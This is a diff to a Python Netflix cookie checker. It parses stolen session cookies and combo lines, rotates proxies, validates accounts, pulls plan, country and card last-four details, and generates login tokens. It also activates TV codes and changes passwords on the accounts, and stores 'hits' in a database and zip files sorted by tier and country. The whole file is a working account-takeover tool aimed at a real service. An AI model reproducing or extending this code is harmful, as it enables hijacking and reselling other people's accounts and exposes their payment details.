@@ -18,7 +18,7 @@ from requests.adapters import HTTPAdapter
 import urllib3
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
-# ===== CONFIG (verbatim) =====
+# ===== CONFIG =====
 NETFLIX_URL = "https://www.netflix.com/account/membership"
 NFT_URL_IOS = "https://ios.prod.ftl.netflix.com/iosui/user/15.48"
 NFT_URL_ANDROID = "https://android13.prod.ftl.netflix.com/graphql"
@@ -77,8 +77,6 @@ LOCALIZED_PLAN_MAP = {
 }
 _SESSION_KEYS = {"NetflixId", "SecureNetflixId", "nfvdid", "gsid"}
 
-# ↓ Full COUNTRY_NAMES dict — paste your original here verbatim
-# (kept short in this preview; copy the entire dict from your PyQt file)
 COUNTRY_NAMES = {
     'AD': 'Andorra', 'AE': 'United Arab Emirates', 'AF': 'Afghanistan', 'AG': 'Antigua and Barbuda',
     'AI': 'Anguilla', 'AL': 'Albania', 'AM': 'Armenia', 'AO': 'Angola', 'AQ': 'Antarctica',
@@ -134,7 +132,7 @@ COUNTRY_NAMES = {
     'ZA': 'South Africa', 'ZM': 'Zambia', 'ZW': 'Zimbabwe'
 }
 
-# ===== CheckResult (verbatim) =====
+
 @dataclass
 class CheckResult:
     status: str = 'ERROR'
@@ -163,9 +161,11 @@ class CheckResult:
     extra_members: int = 0
     issues: list = field(default_factory=list)
 
-# ===== Parsing engine (verbatim) =====
+
+# ===== Parsing engine =====
 def _decode_js_hex(s: str) -> str:
     return re.sub(r'\\x([0-9a-fA-F]{2})', lambda m: chr(int(m.group(1), 16)), s)
+
 
 def _clean_price(s: str) -> str:
     if not s: return s
@@ -173,6 +173,7 @@ def _clean_price(s: str) -> str:
         try: s = s.encode('ascii').decode('unicode_escape')
         except Exception: pass
     return s.replace('\u00a0', ' ').replace('\xa0', ' ').strip()
+
 
 def _parse_date(val) -> str:
     if not val: return ""
@@ -198,6 +199,7 @@ def _parse_date(val) -> str:
         except Exception: pass
     return s
 
+
 def _brace_extract(html_text: str, start_pos: int):
     raw = _decode_js_hex(html_text[start_pos:start_pos + 100000])
     depth = 0; in_str = False; esc = False
@@ -214,14 +216,17 @@ def _brace_extract(html_text: str, start_pos: int):
                     except Exception: return None
     return None
 
+
 def _falcon_val(field_obj):
     return field_obj.get("value") if isinstance(field_obj, dict) else field_obj
+
 
 def _extract_userinfo(html_text: str) -> dict:
     m = re.search(r'"userInfo"\s*:\s*\{[^{]*"data"\s*:\s*(\{)', html_text)
     if not m: return {}
     result = _brace_extract(html_text, m.start(1))
     return result if isinstance(result, dict) else {}
+
 
 def _extract_member_plan(html_text: str) -> dict:
     result = {}
@@ -249,6 +254,7 @@ def _extract_member_plan(html_text: str) -> dict:
     if num_extra is not None: result["num_extra_members"] = int(num_extra) if str(num_extra).isdigit() else 0
     return result
 
+
 def _extract_growth_hold(html_text: str) -> dict:
     result = {}
     m = re.search(r'"isUserOnHold"\s*:\s*(true|false)', html_text, re.IGNORECASE)
@@ -257,6 +263,7 @@ def _extract_growth_hold(html_text: str) -> dict:
     if m: result["service_end_reason"] = m.group(1)
     return result
 
+
 def _extract_growth_account(html_text: str) -> dict:
     result = {}
     m = re.search(r'"currentPlan"\s*:\s*\{"__typename"\s*:\s*"GrowthCustomerPlanPackage".*?"attributes"\s*:\s*\{"__typename"\s*:\s*"GrowthPlanAttributes"[^}]*\}\s*,\s*"name"\s*:\s*"([^"]+)"', html_text)
@@ -264,7 +271,8 @@ def _extract_growth_account(html_text: str) -> dict:
     m = re.search(r'"currentPlan"\s*:\s*\{"__typename"\s*:\s*"GrowthCustomerPlanPackage"\s*,\s*"plan"\s*:\s*\{[^}]*?"planId"\s*:\s*"(\d+)"', html_text)
     if m: result["plan_id"] = m.group(1)
     canonical = None
-    if result.get("plan_id") and result["plan_id"] in GQL_PLAN_ID_MAP: canonical = GQL_PLAN_ID_MAP[result["plan_id"]]
+    if result.get("plan_id") and result["plan_id"] in GQL_PLAN_ID_MAP:
+        canonical = GQL_PLAN_ID_MAP[result["plan_id"]]
     elif result.get("plan_name"):
         pname = result["plan_name"].lower()
         if pname in LOCALIZED_PLAN_MAP:
@@ -282,6 +290,7 @@ def _extract_growth_account(html_text: str) -> dict:
     m = re.search(r'"memberSince"\s*:\s*"(\d{4}-\d{2}-\d{2})', html_decoded)
     if m: result["member_since"] = _parse_date(m.group(1))
     return result
+
 
 def _extract_payment_info(html_text: str) -> dict:
     result = {}
@@ -302,19 +311,25 @@ def _extract_payment_info(html_text: str) -> dict:
         card_type = fv("creditCardType") or fv("paymentType")
         last_four = fv("cardLastFour") or fv("lastFourDigits") or fv("lastFour")
         alt_method = fv("paymentMethod"); display_text = fv("displayText")
-        result["is_third_party"] = bool(is_third); result["partner_name"] = str(partner) if partner else ""
+        result["is_third_party"] = bool(is_third)
+        result["partner_name"] = str(partner) if partner else ""
         parts = []
         if partner and is_third:
             parts.append(str(partner)); result["card_type"] = str(partner)
         elif card_type:
-            ct = str(card_type); result["card_type"] = ct.upper() if len(ct) <= 10 else ct.title(); parts.append(result["card_type"])
+            ct = str(card_type)
+            result["card_type"] = ct.upper() if len(ct) <= 10 else ct.title()
+            parts.append(result["card_type"])
             if last_four:
-                result["card_last4"] = str(last_four); parts.append(f"···· {last_four}")
+                result["card_last4"] = str(last_four)
+                parts.append(f"···· {last_four}")
         elif alt_method:
-            method_str = str(alt_method).upper(); disp = str(display_text).strip() if display_text else ""
-            result["card_type"] = method_str; parts.append(method_str)
+            method_str = str(alt_method).upper()
+            result["card_type"] = method_str
+            parts.append(method_str)
         result["payment"] = " ".join(parts) if parts else ""
     return result
+
 
 def _extract_profiles_list(html_text: str):
     html_decoded = _decode_js_hex(html_text)
@@ -329,7 +344,8 @@ def _extract_profiles_list(html_text: str):
         if isinstance(arr, list) and len(arr) > total_count: total_count = len(arr)
     return names, total_count
 
-# ===== Cookie parsing (verbatim) =====
+
+# ===== Cookie parsing =====
 def parse_combo_line(line: str):
     line = line.strip()
     if not line or "|" not in line or "NetflixId" not in line: return None
@@ -344,8 +360,10 @@ def parse_combo_line(line: str):
         if "=" not in part: continue
         key, _, value = part.partition("=")
         key = key.strip(); value = value.strip()
-        if key in ("NetflixId", "SecureNetflixId", "nfvdid"): result["cookies"][key] = value
+        if key in ("NetflixId", "SecureNetflixId", "nfvdid"):
+            result["cookies"][key] = value
     return result if result["cookies"].get("NetflixId") else None
+
 
 def parse_json_cookies(text: str) -> dict:
     cookies = {}
@@ -353,24 +371,32 @@ def parse_json_cookies(text: str) -> dict:
         data = json.loads(text)
         if isinstance(data, list):
             for item in data:
-                if isinstance(item, dict) and "name" in item and "value" in item: cookies[item["name"]] = item["value"]
+                if isinstance(item, dict) and "name" in item and "value" in item:
+                    cookies[item["name"]] = item["value"]
         elif isinstance(data, dict):
             inner = data.get("cookies")
             if isinstance(inner, list):
                 for item in inner:
-                    if isinstance(item, dict) and "name" in item and "value" in item: cookies[item["name"]] = item["value"]
-            elif isinstance(inner, dict): cookies.update(inner)
-            if not cookies and isinstance(data.get("cookie"), str): cookies = parse_header_cookies(data["cookie"])
-            if not cookies: cookies = data
+                    if isinstance(item, dict) and "name" in item and "value" in item:
+                        cookies[item["name"]] = item["value"]
+            elif isinstance(inner, dict):
+                cookies.update(inner)
+            if not cookies and isinstance(data.get("cookie"), str):
+                cookies = parse_header_cookies(data["cookie"])
+            if not cookies:
+                cookies = data
     except Exception: pass
     return cookies
+
 
 def parse_netscape_cookies(text: str) -> dict:
     cookies = {}
     for raw_line in text.splitlines():
         parts = raw_line.strip().split("\t")
-        if len(parts) >= 7: cookies[parts[5].strip()] = parts[6].strip()
+        if len(parts) >= 7:
+            cookies[parts[5].strip()] = parts[6].strip()
     return cookies
+
 
 def parse_header_cookies(text: str) -> dict:
     cookies = {}
@@ -378,8 +404,10 @@ def parse_header_cookies(text: str) -> dict:
         if "=" in part:
             name, _, value = part.partition("=")
             name = name.strip()
-            if name and len(name) < 80 and "\n" not in name: cookies[name] = value.strip()
+            if name and len(name) < 80 and "\n" not in name:
+                cookies[name] = value.strip()
     return cookies
+
 
 def auto_parse_cookies(text: str) -> dict:
     text = (text or "").strip()
@@ -391,35 +419,44 @@ def auto_parse_cookies(text: str) -> dict:
     if res: return res
     for line in text.splitlines():
         parsed = parse_combo_line(line)
-        if parsed and parsed.get("cookies"): return parsed["cookies"]
+        if parsed and parsed.get("cookies"):
+            return parsed["cookies"]
     if "\n" in text:
         nl_cookies = {}
         for line in text.splitlines():
             line = line.strip()
             if "=" in line and "\t" not in line:
                 name, _, value = line.partition("=")
-                if name.strip() and len(name.strip()) < 80: nl_cookies[name.strip()] = value.strip()
-        if nl_cookies and any(k in nl_cookies for k in _SESSION_KEYS): return nl_cookies
+                if name.strip() and len(name.strip()) < 80:
+                    nl_cookies[name.strip()] = value.strip()
+        if nl_cookies and any(k in nl_cookies for k in _SESSION_KEYS):
+            return nl_cookies
     res = parse_header_cookies(text)
     if res: return res
     m = re.search(r'NetflixId["\s:=]+([^\s;"\',]{15,})', text)
     if m: return {"NetflixId": m.group(1)}
     return {}
 
+
 def format_clean_cookie(cookie_text: str) -> str:
     c = auto_parse_cookies(cookie_text)
-    if not c: return cookie_text.strip()
+    if not c:
+        return cookie_text.strip()
     priority = ["NetflixId", "SecureNetflixId", "nfvdid", "gsid"]
     ordered = []
     for k in priority:
-        if k in c: ordered.append(f"{k}={c[k]}")
+        if k in c:
+            ordered.append(f"{k}={c[k]}")
     for k, v in c.items():
-        if k not in priority: ordered.append(f"{k}={v}")
+        if k not in priority:
+            ordered.append(f"{k}={v}")
     return "; ".join(ordered)
+
 
 def format_netscape_cookie(cookie_text: str) -> str:
     c = auto_parse_cookies(cookie_text)
-    if not c: return cookie_text.strip()
+    if not c:
+        return cookie_text.strip()
     exp = "9999999999"
     lines = ["# Netscape HTTP Cookie File"]
     for k, v in c.items():
@@ -427,7 +464,67 @@ def format_netscape_cookie(cookie_text: str) -> str:
             lines.append(f".netflix.com\tTRUE\t/\tTRUE\t{exp}\t{k}\t{v}")
     return "\n".join(lines)
 
-# ===== Proxy pool (verbatim + proxy params added to helpers) =====
+
+def split_json_cookies(text: str) -> list:
+    """If JSON is a list of accounts, split into individual cookie strings.
+    Handles:
+      - flat list of {name, value}      → single account, return as-is
+      - list of {NetflixId: ...} objects → multi-account
+      - nested list of {name, value}     → multi-account (Cookie-Editor bulk)
+    Otherwise returns [text] unchanged.
+    """
+    try:
+        data = json.loads(text)
+    except Exception:
+        return [text]
+
+    if not isinstance(data, list) or not data:
+        return [text]
+
+    # Case 1: flat list of {name, value} → single account
+    if all(isinstance(x, dict) and "name" in x and "value" in x for x in data):
+        return [text]
+
+    # Case 2: list of dicts with cookie keys → multi-account
+    if all(isinstance(x, dict) for x in data):
+        out = []
+        for obj in data:
+            parts = [f"{k}={v}" for k, v in obj.items() if v]
+            if parts and any("NetflixId" in p or "nfvdid" in p for p in parts):
+                out.append("; ".join(parts))
+        if out:
+            return out
+
+    # Case 3: nested list (Cookie-Editor bulk export)
+    if all(isinstance(x, list) for x in data):
+        out = []
+        for sub in data:
+            if all(isinstance(i, dict) and "name" in i and "value" in i for i in sub):
+                parts = [f"{i['name']}={i['value']}" for i in sub]
+                if any("NetflixId" in p or "nfvdid" in p for p in parts):
+                    out.append("; ".join(parts))
+        if out:
+            return out
+
+    return [text]
+
+
+def split_cookies_from_text(text: str):
+    text = (text or "").strip()
+    if not text: return []
+    if text.startswith(("{", "[")): return [text]
+    if any('\t' in ln for ln in text.splitlines()): return [text]
+    if '\n\n' in text:
+        blocks = [b.strip() for b in text.split('\n\n') if b.strip()]
+        if len(blocks) > 1: return blocks
+    lines = [l.strip() for l in text.splitlines() if l.strip()]
+    if len(lines) > 1:
+        ck_lines = [l for l in lines if 'NetflixId' in l or '|' in l]
+        if len(ck_lines) > 1: return ck_lines
+    return [text]
+
+
+# ===== Proxy pool =====
 def parse_proxy(p: str):
     p = (p or "").strip()
     if not p: return None
@@ -441,6 +538,7 @@ def parse_proxy(p: str):
                 "https": f"http://{parts[2]}:{parts[3]}@{parts[0]}:{parts[1]}"}
     return None
 
+
 def check_proxy(proxy_str: str):
     proxy = parse_proxy(proxy_str)
     if not proxy: return False, "invalid_format", 0.0
@@ -453,6 +551,7 @@ def check_proxy(proxy_str: str):
             if r.status_code == 200: return True, "OK", elapsed
         except Exception: continue
     return False, "dead", 0.0
+
 
 class ProxyPool:
     def __init__(self):
@@ -497,11 +596,14 @@ class ProxyPool:
             return [p['url'] for p in self._proxies if now > self._cooldowns.get(p['url'], 0)]
 
     def __len__(self): return len(self.get_alive_proxies())
+
     @property
     def has(self): return len(self._proxies) > 0
 
-# ===== Sessions (verbatim) =====
+
+# ===== Sessions =====
 _tls = threading.local()
+
 
 def get_session():
     sess = getattr(_tls, 'session', None)
@@ -517,7 +619,8 @@ def get_session():
         _tls.session = sess
     return sess
 
-# ===== NFT token gen (proxy-aware) =====
+
+# ===== NFT token gen =====
 def generate_nftoken_ios(cookies: dict, proxy: Optional[str] = None) -> dict:
     if not cookies.get("NetflixId"): return {"success": False, "error": "NetflixId missing"}
     proxies = parse_proxy(proxy) if proxy else None
@@ -551,6 +654,7 @@ def generate_nftoken_ios(cookies: dict, proxy: Optional[str] = None) -> dict:
     except Exception: pass
     return {"success": False, "error": "iOS endpoint failed"}
 
+
 def generate_nftoken_android(cookies: dict, proxy: Optional[str] = None) -> dict:
     if not cookies.get("NetflixId"): return {"success": False, "error": "NetflixId missing"}
     proxies = parse_proxy(proxy) if proxy else None
@@ -576,6 +680,7 @@ def generate_nftoken_android(cookies: dict, proxy: Optional[str] = None) -> dict
     except Exception: pass
     return {"success": False, "error": "Android endpoint failed"}
 
+
 def generate_nftoken(cookies: dict, proxy: Optional[str] = None) -> dict:
     res = generate_nftoken_ios(cookies, proxy)
     if res.get("success"): return res
@@ -585,7 +690,8 @@ def generate_nftoken(cookies: dict, proxy: Optional[str] = None) -> dict:
             "pc_url": "https://www.netflix.com/login",
             "mobile_url": "https://www.netflix.com/login"}
 
-# ===== Main checker (verbatim + proxy to nftoken) =====
+
+# ===== Main checker =====
 def check_cookie_logic(cookie_text: str, proxy: Optional[str] = None) -> CheckResult:
     cookie_text = cookie_text.strip()
     combo = parse_combo_line(cookie_text)
@@ -702,6 +808,7 @@ def check_cookie_logic(cookie_text: str, proxy: Optional[str] = None) -> CheckRe
         proxy_used=proxy or "", attempts=1, extra_members=extra_members, issues=[],
     )
 
+
 def check_with_retry(cookie_text: str, proxy_pool: ProxyPool,
                      retry_count: int, stop_flag: threading.Event) -> CheckResult:
     last = CheckResult(status="ERROR", msg="Exhausted retries",
@@ -726,12 +833,9 @@ def check_with_retry(cookie_text: str, proxy_pool: ProxyPool,
         last = result
     return last
 
-# ===== TV activation (proxy-aware, thread-free) =====
+
+# ===== TV activation =====
 def tv_activate(cookies_list, code, proxy_pool=None, stop_flag=None, progress_cb=None):
-    """
-    cookies_list: list of (email, cookie)
-    Returns: (success: bool, message: str, email: str|None)
-    """
     code = re.sub(r'\D', '', (code or "").strip())[:12]
     if not code:
         return False, "TV code must contain numbers.", None
@@ -758,7 +862,6 @@ def tv_activate(cookies_list, code, proxy_pool=None, stop_flag=None, progress_cb
             for k, v in cookies.items():
                 s.cookies.set(k, v, domain=".netflix.com", path="/")
 
-            # harvest CSRF
             csrf = ""
             try:
                 r = s.get("https://www.netflix.com/account/tv/activate", timeout=15, verify=False)
@@ -824,7 +927,8 @@ def tv_activate(cookies_list, code, proxy_pool=None, stop_flag=None, progress_cb
 
     return False, f"TV activation failed → {last_error}", None
 
-# ===== Password changer (proxy-aware) =====
+
+# ===== Password changer =====
 def change_password(netflix_id, old_pw, new_pw, proxy=None):
     proxies = parse_proxy(proxy) if proxy else None
     try:
@@ -846,7 +950,8 @@ def change_password(netflix_id, old_pw, new_pw, proxy=None):
     except Exception as e:
         return False, f"Error: {e}"
 
-# ===== DB (verbatim) =====
+
+# ===== DB =====
 def init_db(db_path="netflix_hits.db"):
     conn = sqlite3.connect(db_path)
     c = conn.cursor()
@@ -854,6 +959,7 @@ def init_db(db_path="netflix_hits.db"):
                  (email TEXT PRIMARY KEY, tier TEXT, country TEXT, plan TEXT,
                   price TEXT, login_url TEXT, cookie TEXT, timestamp TEXT)''')
     conn.commit(); conn.close()
+
 
 def save_hit_db(r: CheckResult, db_path="netflix_hits.db"):
     if r.status not in ("HIT", "ON_HOLD", "FREE"): return
@@ -866,11 +972,13 @@ def save_hit_db(r: CheckResult, db_path="netflix_hits.db"):
         conn.commit(); conn.close()
     except Exception: pass
 
-# ===== Export (verbatim) =====
+
+# ===== Export =====
 def build_hits_zip(hits) -> io.BytesIO:
     zb = io.BytesIO()
     struct = defaultdict(lambda: defaultdict(list))
-    for r in hits: struct[r.tier or "OTHER"][(r.country_code or "XX").upper()].append(r)
+    for r in hits:
+        struct[r.tier or "OTHER"][(r.country_code or "XX").upper()].append(r)
     with zipfile.ZipFile(zb, 'w', zipfile.ZIP_DEFLATED) as z:
         for tier, countries in struct.items():
             for cc, group in countries.items():
@@ -883,18 +991,3 @@ def build_hits_zip(hits) -> io.BytesIO:
                 z.writestr(f"{tier}/{cc}.txt", txt.encode('utf-8', 'replace'))
     zb.seek(0)
     return zb
-
-# ===== Cookie-file splitting for Telegram uploads =====
-def split_cookies_from_text(text: str):
-    text = (text or "").strip()
-    if not text: return []
-    if text.startswith(("{", "[")): return [text]
-    if any('\t' in ln for ln in text.splitlines()): return [text]
-    if '\n\n' in text:
-        blocks = [b.strip() for b in text.split('\n\n') if b.strip()]
-        if len(blocks) > 1: return blocks
-    lines = [l.strip() for l in text.splitlines() if l.strip()]
-    if len(lines) > 1:
-        ck_lines = [l for l in lines if 'NetflixId' in l or '|' in l]
-        if len(ck_lines) > 1: return ck_lines
-    return [text]
